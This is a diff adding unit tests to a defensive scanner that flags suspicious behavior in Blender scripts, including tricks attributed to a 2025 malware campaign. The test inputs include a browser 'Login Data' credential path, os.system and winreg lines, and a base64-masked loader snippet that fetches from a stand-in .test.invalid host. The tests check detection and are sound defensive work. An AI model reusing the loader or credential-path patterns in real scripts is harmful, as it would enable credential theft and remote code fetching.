@@ -1,5 +1,6 @@
 # SPDX-License-Identifier: GPL-3.0-or-later
 import base64
+import time
 import unittest
 from pathlib import Path
 
@@ -40,8 +41,8 @@ class Behaviors(unittest.TestCase):
             "network": "import urllib.request\nurllib.request.urlopen('x')",
             "programs": "import os\nos.system('x')",
             "files": "open('a.txt', 'w')",
-            "dynamic": "exec(x)",
-            "encoded": "import base64\nbase64.b64decode(x)",
+            "dynamic": "exec('x = 1')",
+            "encoded": "import base64\nbase64.b64decode('YWJj')",
             "startup": "import winreg",
             "secrets": "p = 'Chrome/User Data/Default/Login Data'",
             "persistent": "import bpy\nbpy.app.handlers.load_post.append(f)",
@@ -138,6 +139,76 @@ class MoreHiding(unittest.TestCase):
                 self.assertEqual(kinds(code), set())
 
 
+class ReportedCampaign(unittest.TestCase):
+    """Tricks that public reports describe for the 2025 campaign.
+
+    See tests/make_campaign_samples.py for the sources.
+    """
+    def test_only_the_added_lines_of_a_real_rig_script_are_flagged(self):
+        body = sample_script("campaign_rig_script.blend")
+        genuine = body[:body.index("import base64 as _b6")]
+        self.assertGreater(genuine.count("\n"), 1000)
+        self.assertEqual(analyze(genuine).behaviors, [])
+        found = analyze(body).behaviors
+        self.assertLessEqual({"network", "programs", "encoded"}, {b.kind for b in found})
+        self.assertGreater(min(b.line for b in found), genuine.count("\n"))
+
+    def test_masked_address_is_revealed(self):
+        found = analyze(sample_script("campaign_rig_script.blend"))
+        self.assertIn("https://{}.test.invalid/{}", found.addresses)
+
+    def test_loader_address_is_listed(self):
+        found = analyze(sample_script("campaign_loader.blend"))
+        self.assertIn("https://loader.test.invalid/get-link", found.addresses)
+
+    def test_mask_of_any_length_is_removed(self):
+        secret = base64.b64encode(b"https://test.invalid/a").decode()
+        for prefix in ("", "x", "xy", "xyz", "wxyz", "k3v9z", "p0w2r8t1q", "#!", "ab-_: "):
+            for text in (prefix + secret, prefix + secret.rstrip("=")):
+                with self.subTest(text):
+                    found = analyze(f"x = [{text!r}]")
+                    self.assertEqual(found.addresses, ["https://test.invalid/a"])
+                    self.assertEqual({b.kind for b in found.behaviors}, {"encoded"})
+
+    def test_address_hidden_in_pieces_is_declared_unknown(self):
+        """The reports say the address was put together from decoded pieces."""
+        host = base64.b64encode(b"loader.test.invalid").decode()
+        code = ("import base64, urllib.request\n"
+                f"p = ['k3v9z{host}']\n"
+                "for h in p:\n"
+                "    h = base64.b64decode(h[5:]).decode('utf-8')\n"
+                "    urllib.request.urlopen(f'https://{h}/get-link')\n")
+        self.assertLessEqual({"network", "encoded", "unknown"}, kinds(code))
+
+    def test_ordinary_long_words_reveal_nothing(self):
+        found = analyze("x = 'transform_constraint_system/upper_arm_fk_controls internationalization'")
+        self.assertEqual((found.addresses, found.behaviors), ([], []))
+
+
+class NotWorkedOut(unittest.TestCase):
+    """When the code hides its next step, the report has to admit it."""
+    def test_unknown_code_or_data_is_declared(self):
+        for code in ("exec(x)", "eval(x)", "exec(compile(x, 'a', 'exec'))", "__import__(x)",
+                     "import importlib\nimportlib.import_module(x)", "import base64\nbase64.b64decode(x)",
+                     "import base64\nbase64.b64decode(x).decode()", "import lzma\nlzma.decompress(b'x')",
+                     "import base64\nbase64.b64decode('abc')", "import os\ngetattr(os, x)('a')",
+                     "exec(''.join(chr(n ^ 7) for n in [1, 2]))"):
+            with self.subTest(code):
+                self.assertIn("unknown", kinds(code))
+
+    def test_own_harder_variants_are_declared(self):
+        for name in ("variant_hidden_names.blend", "variant_numbers.blend"):
+            with self.subTest(name):
+                self.assertIn("unknown", kinds(sample_script(name)))
+
+    def test_known_code_is_not_declared_unknown(self):
+        for code in ("exec('x = 1')", "eval('1 + 1')", "exec(compile('x = 1', 'a', 'exec'))",
+                     "__import__('math')", "import base64\nbase64.b64decode('YWJj').decode()",
+                     "import re\nre.compile(x)", "model.eval(x)", "import os\ngetattr(os, 'sep')"):
+            with self.subTest(code):
+                self.assertNotIn("unknown", kinds(code))
+
+
 class Unreadable(unittest.TestCase):
     def test_invalid_python_is_declared_unreadable(self):
         self.assertFalse(analyze('print "old python"').readable)
@@ -145,6 +216,15 @@ class Unreadable(unittest.TestCase):
     def test_extreme_nesting_is_declared_unreadable(self):
         self.assertFalse(analyze("(" * 5000 + ")" * 5000).readable)
         self.assertFalse(analyze("x = " + "+".join(["a"] * 50000)).readable)
+
+    def test_repeated_text_cannot_stall_the_analysis(self):
+        """A file made to keep the tool busy forever would be a way around it."""
+        started = time.monotonic()
+        analyze("x = '" + "start menu " * 60_000 + "'")
+        self.assertLess(time.monotonic() - started, 5)
+
+    def test_startup_folder_is_found_after_a_decoy(self):
+        self.assertEqual(kinds("x = '" + "start menu " * 50 + r"start menu\\programs\\startup'"), {"startup"})
 
     def test_null_bytes_are_declared_unreadable(self):
         self.assertFalse(analyze("a = 1\0").readable)
